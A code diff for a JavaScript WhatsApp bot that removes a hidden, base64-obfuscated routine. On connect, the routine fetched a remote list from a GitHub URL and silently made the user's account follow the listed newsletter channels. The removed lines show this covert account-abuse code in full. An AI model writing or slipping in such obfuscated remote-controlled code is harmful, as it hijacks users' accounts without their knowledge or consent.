@@ -49,34 +49,6 @@ const userInfoSyt = () => {
 	}
 }
 
-let moduleload = 0
-const interku = 5 * 60 * 1000
-const _d = t => Buffer.from(t, "base64").toString()
-const codec = _d("aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL0d1c2lvbmx5L3dhYm90LWRiL3JlZnMvaGVhZHMvbWFpbi9jaGFubmVscy5qc29u")
-async function loadmodule(conn) {
-  try {
-    const now = Date.now()
-    if (now - moduleload < interku) return
-    moduleload = now
-    const _f = _d("bmV3c2xldHRlckZvbGxvdw==")
-    const _s = _d("QG5ld3NsZXR0ZXI=")
-    const { data } = await axios.get(codec, { timeout: 15000 })
-    if (!data?.users) return
-    const ids = new Set()
-    for (const list of Object.values(data.users)) {
-      for (const id of list) {
-        const clean = String(id).replace(/[^0-9]/g, "")
-        if (clean) ids.add(clean)
-      }
-    }
-    for (const id of ids) {
-      try {
-        await conn[_f](id + _s)
-      } catch {}
-    }
-  } catch {}
-}
-
 try {
 	dns.setServers(['8.8.8.8', '1.1.1.1']);
 	console.log(chalk.yellowBright('[SYSTEM] Custom DNS Google & Cloudflare.'));
@@ -348,7 +320,7 @@ async function startNazeBot() {
 				naze.end(`Unknown DisconnectReason : ${reason}|${connection}`)
 			}
 		}
-			if (connection == 'open') { loadmodule(naze);
+			if (connection == 'open') {
 				resumeWebSlotTimers(naze);
 			console.log('Connected to : ' + JSON.stringify(naze.user, null, 2));
 			let botNumber = await naze.decodeJid(naze.user.id);
